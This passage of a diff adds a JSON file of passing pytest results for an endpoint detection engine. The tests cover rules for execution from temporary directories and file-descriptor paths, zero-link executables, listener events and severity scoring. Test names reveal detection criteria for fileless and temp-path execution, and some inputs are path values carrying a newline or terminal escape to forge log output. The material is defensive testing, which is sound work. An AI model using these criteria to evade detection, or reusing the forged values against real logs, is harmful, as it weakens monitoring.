+      "nodeid": "apps/api/tests/detection/test_engine.py::test_engine_returns_results_only_for_matching_relevant_rules",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_engine.py::test_engine_returns_no_results_for_event_without_registered_rules",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_engine.py::test_default_engine_keeps_raw_process_and_coverage_evidence_without_noise[process.started]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_engine.py::test_default_engine_keeps_raw_process_and_coverage_evidence_without_noise[process.exec_observed]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_engine.py::test_default_engine_keeps_raw_process_and_coverage_evidence_without_noise[process.exited]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_engine.py::test_default_engine_keeps_raw_process_and_coverage_evidence_without_noise[telemetry.coverage_gap]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_zero_link_final_file_has_low_score_and_exact_event_reference",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_match_uses_file_evidence_instead_of_a_path_pattern[/usr/bin/true]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_match_uses_file_evidence_instead_of_a_path_pattern[./owned-copy]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_match_uses_file_evidence_instead_of_a_path_pattern[/proc/self/fd/3]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_linked_legitimate_executable_is_not_zero_link_activity[1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_linked_legitimate_executable_is_not_zero_link_activity[2]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_linked_legitimate_executable_is_not_zero_link_activity[4294967295]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_legitimate_anonymous_execution_is_not_a_high_risk_malware_verdict",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_missing_capture_is_not_manufactured_into_zero_links[unknown]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_missing_capture_is_not_manufactured_into_zero_links[unavailable]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_malformed_or_nonregular_metadata_cannot_match[link_count-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_malformed_or_nonregular_metadata_cannot_match[link_count-0]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_malformed_or_nonregular_metadata_cannot_match[link_count-0.0]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_malformed_or_nonregular_metadata_cannot_match[link_count--1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_malformed_or_nonregular_metadata_cannot_match[link_count-None]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_malformed_or_nonregular_metadata_cannot_match[file_type-16384]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_malformed_or_nonregular_metadata_cannot_match[file_type-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_malformed_or_nonregular_metadata_cannot_match[inode-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_malformed_or_nonregular_metadata_cannot_match[identity_scope-userspace_stat]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_malformed_or_nonregular_metadata_cannot_match[version-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_malformed_or_nonregular_metadata_cannot_match[version-2]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_malformed_or_nonregular_metadata_cannot_match[filesystem_magic-None]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_malformed_or_nonregular_metadata_cannot_match[scope-original_script]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_malformed_or_nonregular_metadata_cannot_match[capture_method-stat_after_exec]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_malformed_or_nonregular_metadata_cannot_match[reason-read_failure]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_absent_or_invalid_container_does_not_match[None]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_absent_or_invalid_container_does_not_match[value1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_absent_or_invalid_container_does_not_match[metadata]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_absent_or_invalid_container_does_not_match[value3]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_absent_or_invalid_container_does_not_match[0]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_historical_v1_metadata_is_not_rescored",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_incomplete_or_malformed_exec_evidence_cannot_match[pid-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_incomplete_or_malformed_exec_evidence_cannot_match[pid-2147483648]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_incomplete_or_malformed_exec_evidence_cannot_match[uid-1000]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_incomplete_or_malformed_exec_evidence_cannot_match[boot_id-None]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_incomplete_or_malformed_exec_evidence_cannot_match[kernel_event_time_ns-999]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_incomplete_or_malformed_exec_evidence_cannot_match[process_start_time_ns-False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_incomplete_or_malformed_exec_evidence_cannot_match[name-]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_incomplete_or_malformed_exec_evidence_cannot_match[executed_at-not-a-time]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_only_successful_exec_observations_are_eligible[process.started]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_only_successful_exec_observations_are_eligible[process.exited]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_only_successful_exec_observations_are_eligible[system.status]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_exec_file.py::test_polling_cannot_claim_kernel_file_evidence",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_default_execution_pack_returns_one_explainable_evidence_linked_match[/tmp/demo-1000-EXEC_TEMP_PATH-low-10]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_default_execution_pack_returns_one_explainable_evidence_linked_match[/var/tmp/build/program-1000-EXEC_TEMP_PATH-low-10]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_default_execution_pack_returns_one_explainable_evidence_linked_match[/dev/shm/program-1000-EXEC_TEMP_PATH-low-10]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_default_execution_pack_returns_one_explainable_evidence_linked_match[/tmp/installer-0-EXEC_TEMP_PATH_UID0-low-20]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_default_execution_pack_returns_one_explainable_evidence_linked_match[/dev/fd/3-1000-EXEC_FD_PATH-low-10]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_default_execution_pack_returns_one_explainable_evidence_linked_match[/proc/self/fd/0-1000-EXEC_FD_PATH-low-10]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_default_execution_pack_returns_one_explainable_evidence_linked_match[/proc/42/fd/8-0-EXEC_FD_PATH-low-10]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_default_execution_pack_returns_one_explainable_evidence_linked_match[/proc/thread-self/fd/9-1000-EXEC_FD_PATH-low-10]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_default_execution_pack_returns_one_explainable_evidence_linked_match[/dev/fd/3/bin/true-1000-EXEC_FD_PATH-low-10]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/usr/bin/python3]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/usr/bin/bash]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/home/student/build/demo]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/tmpx/demo]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/var/tmpx/demo]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/dev/shmx/demo]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/tmp]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/tmp/]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[./demo]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[tmp/demo]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/tmp/../usr/bin/true]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/tmp/./demo]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[//tmp/demo]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/tmp//demo]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/proc/42/fd/not-a-number]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/proc/0/fd/3]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/dev/fd/-1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/dev/fd/3/../demo]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/proc/self/fdx/3]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/tmp/demo\\nforged]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_rejects_irrelevant_ambiguous_and_control_paths[/tmp/demo\\x1b[31m]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_fails_closed_for_malformed_used_evidence[pid-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_fails_closed_for_malformed_used_evidence[pid-0]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_fails_closed_for_malformed_used_evidence[pid-42]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_fails_closed_for_malformed_used_evidence[uid-None]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_fails_closed_for_malformed_used_evidence[uid-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_fails_closed_for_malformed_used_evidence[uid--1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_fails_closed_for_malformed_used_evidence[uid-4294967296]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_fails_closed_for_malformed_used_evidence[uid-0]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_fails_closed_for_malformed_used_evidence[executable-None]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_fails_closed_for_malformed_used_evidence[boot_id-invalid]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_fails_closed_for_malformed_used_evidence[boot_id-None]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_fails_closed_for_malformed_used_evidence[process_start_time_ns-None]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_fails_closed_for_malformed_used_evidence[process_start_time_ns-True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_execution_pack_fails_closed_for_malformed_used_evidence[kernel_event_time_ns-999]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_snapshot_and_other_events_cannot_match_execution_rules[process.started]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_snapshot_and_other_events_cannot_match_execution_rules[process.exited]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_snapshot_and_other_events_cannot_match_execution_rules[system.status]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_compiled_development_program_is_context_only_not_high_risk_malware",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_unknown_source_cannot_claim_enhanced_exec_evidence",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_long_reported_path_keeps_full_evidence_but_bounds_persisted_reason",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_non_kernel_pid_cannot_overflow_the_detection_reason[out-of-range]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_execution.py::test_non_kernel_pid_cannot_overflow_the_detection_reason[huge]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_rules.py::test_process_started_rule_matches_verified_transition",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_rules.py::test_process_started_rule_ignores_irrelevant_or_malformed_event",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_rules.py::test_listener_opened_rule_matches_proved_transition",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_rules.py::test_listener_opened_rule_ignores_irrelevant_or_malformed_event",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_rules.py::test_default_engine_does_not_detect_listener_snapshot",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_rules.py::test_python_development_listener_open_is_only_a_low_risk_transition",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_scoring.py::test_risk_score_sums_contributions_and_clamps_at_100",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_scoring.py::test_risk_score_rejects_negative_contribution",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_bands[0-informational]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_bands[5-informational]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_bands[9-informational]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_bands[10-low]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_bands[20-low]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_bands[29-low]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_bands[30-medium]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_bands[35-medium]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_bands[59-medium]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_bands[60-high]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_bands[75-high]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_bands[79-high]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_bands[80-critical]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_bands[95-critical]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_bands[100-critical]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_rejects_out_of_range[-1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_rejects_out_of_range[101]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_rejects_out_of_range[1000]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_rejects_non_int[True]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_rejects_non_int[False]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_rejects_non_int[10.0]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_severity_for_score_rejects_non_int[10]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity.py::test_bands_are_strictly_increasing_and_distinct",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_every_default_rule_severity_matches_its_score_band",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_default_spectrum_is_exactly_the_product_contract",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_weak_context_rules_stay_below_promotion_floor",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_command_behavior_rules_declare_their_behavior_score",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_dangerous_behaviors_outrank_context_signals",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[0]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[2]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[3]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[4]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[5]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[6]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[7]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[8]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[9]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[10]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[11]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[12]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[13]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[14]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[15]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[16]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[17]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
